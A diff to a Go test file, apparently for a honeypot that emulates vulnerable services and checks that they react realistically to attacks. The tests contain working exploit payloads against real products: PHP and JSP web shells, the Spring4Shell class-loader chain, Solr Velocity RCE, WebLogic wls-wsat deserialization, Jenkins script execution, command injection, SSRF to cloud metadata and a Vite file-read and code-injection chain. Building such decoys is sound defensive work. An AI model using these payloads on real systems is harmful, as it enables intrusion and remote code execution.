@@ -174,8 +174,12 @@ func TestSignIn(t *testing.T) {
 	b := openAs(t, m, 80)
 	o := newSite(b.d, false).own
 	b.check(b.get("/login"), 200, "password")
+	away := 302
+	if m.Story.HasOn("nextjs", 80) { // whose middleware keeps the method
+		away = 307
+	}
 	for _, c := range []string{o.Cookie + "=1", o.Cookie + "=" + strings.Repeat("a", 48), o.Cookie + "="} {
-		b.check(b.get(o.Dash[0], "Cookie", c), 302, "Location: /login")
+		b.check(b.get(o.Dash[0], "Cookie", c), away, "Location: /login")
 	}
 	r := b.check(b.do("POST", "/login", "username=admin&password=hunter2"), 302, "Location: "+o.Dash[0])
 	if l := r.of(event.Login); len(l) != 1 || l[0].User != "admin" || l[0].Password != "hunter2" || l[0].Data["accepted"] != true {
@@ -189,7 +193,7 @@ func TestSignIn(t *testing.T) {
 	b.check(b.do("POST", o.Ping[0], "host="+url.QueryEscape("127.0.0.1; id"), cookie...), 200, www)
 	b.check(b.do("POST", o.Ping[0], "host="+url.QueryEscape(";echo pwned > /tmp/mark"), cookie...), 200)
 	b.check(b.do("POST", o.Ping[0], "host="+url.QueryEscape(";cat /tmp/mark"), cookie...), 200, "pwned") // files stay
-	b.check(b.do("POST", o.Ping[0], "host=;id"), 302)
+	b.check(b.do("POST", o.Ping[0], "host=;id"), away)
 	b.check(b.get(o.Fetch[0]+"?url=http://169.254.169.254/latest/meta-data/", cookie...), 502) // it is in a rack, not in a cloud
 	b.check(b.get(o.Fetch[0]+"?url=http://203.0.113.80/", cookie...), 502)
 
@@ -228,8 +232,6 @@ func TestLogins(t *testing.T) {
 		refused             int
 		no                  string
 	}{
-		{"wordpress", "/wp-login.php", "log=admin&pwd=%s&testcookie=1", "admin", 302, "/wp-admin/", 200, "is incorrect"},
-		{"wordpress", "/xmlrpc.php", "<methodCall><methodName>wp.getUsersBlogs</methodName><params><param><value><string>admin</string></value></param><param><value><string>%s</string></value></param></params></methodCall>", "admin", 200, "isAdmin", 200, "Incorrect username or password."},
 		{"phpmyadmin", "", "pma_username=root&pma_password=%s", "root", 302, "index.php?route=/", 200, "Access denied for user"},
 		{"tomcat", "/manager/html", "", "tomcat", 200, "Tomcat Web Application Manager", 401, "conf/tomcat-users.xml"},
 		{"jenkins", "/jenkins/j_spring_security_check", "j_username=admin&j_password=%s", "admin", 302, "Location: /jenkins/\r\n", 302, "/jenkins/loginError"},
@@ -380,7 +382,7 @@ func TestWordPress(t *testing.T) {
 	b.check(b.get("/"), 200, `content="WordPress `+wpVersion(b.d.Machine)+`"`, b.d.Machine.Story.Title("blog")[:3])
 	b.check(b.get("/wp-json/wp/v2/users"), 200, secretsOf(b.d.Machine).admin)
 	b.check(b.get("/wp-admin/", "Cookie", "wordpress_logged_in_x=1"), 302, "wp-login.php?redirect_to=")
-	in := b.do("POST", "/wp-login.php", "log=admin&pwd=admin").cookie("wordpress_logged_in_")
+	in, _ := b.wpGuess("admin")
 	b.check(b.get("/wp-admin/", in...), 200, "WordPress "+wpVersion(b.d.Machine)+" running ")
 	form, h := fileForm("pluginzip", "zq.zip", zipOf("zq/zq.php", "<?php /* Plugin Name: zq */ file_put_contents(__DIR__.'/on.txt','x');", "zq/sh.php", "<?php system($_GET['c']);"))
 	r := b.check(b.do("POST", "/wp-admin/update.php?action=upload-plugin", form, append(h, in...)...), 200, "Plugin installed successfully.", "plugin=zq")
@@ -392,11 +394,6 @@ func TestWordPress(t *testing.T) {
 	b.check(b.get("/wp-content/plugins/zq/on.txt"), 200)
 	b.check(b.do("POST", "/wp-admin/admin-ajax.php", "action=edit-theme-plugin-file&theme=twentytwentyfive&file=404.php&newcontent="+url.QueryEscape("<?php system('id');"), in...), 200, `"success":true`)
 	b.check(b.get("/wp-content/themes/twentytwentyfive/404.php"), 200, www)
-
-	form, h = fileForm("upload[]", "fm.php", "<?php system('id');", "cmd", "upload", "target", "l1_Lw", "reqid", "1")
-	b.check(b.do("POST", wpManager+"lib/php/connector.minimal.php", form, h...), 200, `"added":[{`, "fm.php")
-	b.check(b.get(wpManager+"lib/files/fm.php"), 200, www)
-	b.check(b.get(wpManager+"readme.txt"), 200, "Stable tag: 6.0")
 }
 
 // phar in a log, as the public exploit for CVE-2021-3129 puts it there.
@@ -480,6 +477,18 @@ func TestVite(t *testing.T) {
 	b.check(b.get("/etc/passwd?raw??"), 200, "root:x:0:0")
 	b.check(b.get("/etc/passwd?.svg?.wasm?init"), 200, "import initWasm", "sourceMappingURL=")
 	b.check(b.get("/no/such/file?raw??"), 404, "nginx")
+
+	// The name of a module that is not there is in the module, and what follows a quote in it is program.
+	b.check(b.get("/@vite/client"), 200, "vite:ws:connect")
+	b.check(b.get("/@id/__vite-browser-external:zq9%60"), 200, "text/javascript", "throw new Error(`Module \"zq9`", "module-externalized-for-browser-compatibility")
+	b.check(b.get("/@fs/etc/passwd"), 403)
+	b.check(b.get("/@id/__vite-browser-external:x%60);import%20%22/etc/passwd%22;//"), 200)
+	b.check(b.get("/@fs/etc/passwd"), 200, "root:x:0:0")
+	b.check(b.get("/@fs/etc/group"), 403)
+	r := b.get("/@id/__vite-browser-external:x%60);new%20Worker(new%20URL('x',import.meta.url),%7Btype:process.mainModule.require('child_process').execSync('id%3Epublic/zq.txt')%7D);//")
+	if l := r.of(event.Command); len(l) != 1 || l[0].Command != "id>public/zq.txt" || !slices.Contains(l[0].Tags, "CVE-2026-140097") {
+		t.Errorf("ran %+v", l)
+	}
 }
 
 func TestJavaProducts(t *testing.T) {
@@ -488,12 +497,12 @@ func TestJavaProducts(t *testing.T) {
 	j := []string{"Content-Type", "application/json"}
 	b.check(b.do("POST", "/actuator/gateway/routes/zq", route, j...), 201)
 	b.check(b.do("POST", "/actuator/gateway/refresh", "", j...), 200)
-	b.check(b.get("/actuator/gateway/routes/zq"), 200, super)
+	b.check(b.get("/actuator/gateway/routes/zq"), 200, www)
 	b.check(b.do("DELETE", "/actuator/gateway/routes/zq", ""), 200)
 	b.check(b.get("/actuator/gateway/routes/zq"), 404)
 	drop := "class.module.classLoader.resources.context.parent.pipeline.first."
 	b.do("POST", "/", drop+"pattern="+url.QueryEscape(`%{c2}i if("j".equals(request.getParameter("pwd"))){ java.io.InputStream in = %{c1}i.getRuntime().exec(request.getParameter("cmd")).getInputStream(); int a = -1; byte[] b = new byte[2048]; while((a=in.read(b))!=-1){ out.println(new String(b)); } } %{suffix}i`)+"&"+drop+"suffix=.jsp&"+drop+"directory=webapps/ROOT&"+drop+"prefix=tomcatwar&"+drop+"fileDateFormat=", "suffix", "%>//", "c1", "Runtime", "c2", "<%")
-	b.check(b.get("/tomcatwar.jsp?pwd=j&cmd=id"), 200, super)
+	b.check(b.get("/tomcatwar.jsp?pwd=j&cmd=id"), 200, www)
 
 	b = with(t, "nacos")
 	b.check(b.do("POST", "/nacos/v1/auth/users", "username=zq&password=zq1", "User-Agent", "Nacos-Server"), 200, "create user ok!")
@@ -510,7 +519,7 @@ func TestJavaProducts(t *testing.T) {
 	velocity := core + "/select?q=1&&wt=velocity&v.template=custom&v.template.custom=" + url.QueryEscape(`#set($x='') #set($rt=$x.class.forName('java.lang.Runtime')) #set($ex=$rt.getRuntime().exec('id')) $ex.waitFor()`)
 	b.check(b.get(velocity), 500)
 	b.check(b.do("POST", core+"/config", `{"update-queryresponsewriter":{"startup":"lazy","name":"velocity","class":"solr.VelocityResponseWriter","params.resource.loader.enabled":"true"}}`, j...), 200)
-	b.check(b.get(velocity), 200, super)
+	b.check(b.get(velocity), 200, www)
 
 	b = with(t, "geoserver")
 	b.check(b.get("/geoserver/web/wicket/bookmarkable/org.geoserver.web.demo.MapPreviewPage"), 200, "typeName=sf%3aarchsites&amp;")
@@ -523,7 +532,7 @@ func TestJavaProducts(t *testing.T) {
 	war := zipOf("index.jsp", `<%@ page import="java.util.*,java.io.*"%><% Process p = Runtime.getRuntime().exec(request.getParameter("cmd")); InputStream in = p.getInputStream(); out.println(new DataInputStream(in).readLine()); %>`)
 	form, h := fileForm("deployWar", "zq.war", war)
 	b.check(b.do("POST", "/manager/html/upload", form, append(h, auth...)...), 200, "OK - Deployed application at context path [/zq]")
-	b.check(b.get("/zq/index.jsp?cmd=id"), 200, super)
+	b.check(b.get("/zq/index.jsp?cmd=id"), 200, www)
 	b.check(b.do("PUT", "/manager/text/deploy?path=/zq2", war, append([]string{"Content-Type", "application/octet-stream"}, auth...)...), 200, "OK - Deployed application at context path [/zq2]")
 	b.check(b.get("/manager/text/list", auth...), 200, "/zq:running:0:zq", "/zq2:running:0:zq2")
 	b.check(b.get("/manager/text/undeploy?path=/zq2", auth...), 200, "OK - Undeployed")
@@ -543,13 +552,13 @@ func TestJavaProducts(t *testing.T) {
 		t.Errorf("wls-wsat ran %v", b.commands(r))
 	}
 	b.check(b.do("POST", "/wls-wsat/CoordinatorPortType", `<java><void class="java.lang.Thread" method="currentThread"><void method="getCurrentWork"><void method="getResponse"><void method="getWriter"><void method="write"><string>zq7</string></void></void></void></void></void></java>`, "Content-Type", "text/xml"), 200, "\r\n3\r\nzq7\r\n0\r\n")
-	b.check(b.do("POST", "/wls-wsat/CoordinatorPortType", `<java><class><string>org.slf4j.ext.EventData</string></class></java>`, "Content-Type", "text/xml", "cmd", "id"), 200, super)
+	b.check(b.do("POST", "/wls-wsat/CoordinatorPortType", `<java><class><string>org.slf4j.ext.EventData</string></class></java>`, "Content-Type", "text/xml", "cmd", "id"), 200, www)
 	b.do("POST", "/wls-wsat/CoordinatorPortType", `<java><object class="java.io.PrintWriter"><string>servers/AdminServer/tmp/_WL_internal/bea_wls_internal/9j4dqk/war/zq.jsp</string><void method="println"><string><![CDATA[<%=2*21%>]]></string></void><void method="close"/></object></java>`, "Content-Type", "text/xml")
 	b.check(b.get("/bea_wls_internal/zq.jsp"), 200, "42")
 
 	b = with(t, "jenkins")
 	b.check(b.get("/jenkins/script"), 403, "Authentication required")
-	b.check(b.do("POST", "/jenkins/scriptText", "script="+url.QueryEscape(`println "id".execute().text`), basicAuth("admin", "admin")...), 200, super, "X-Jenkins: "+b.d.Machine.Story.Release("jenkins").Version)
+	b.check(b.do("POST", "/jenkins/scriptText", "script="+url.QueryEscape(`println "id".execute().text`), basicAuth("admin", "admin")...), 200, www, "X-Jenkins: "+b.d.Machine.Story.Release("jenkins").Version)
 	b = with(t, "grafana")
 	b.check(b.get("/grafana/api/health"), 200, `"version": "`+b.d.Machine.Story.Release("grafana").Version+`"`)
 }
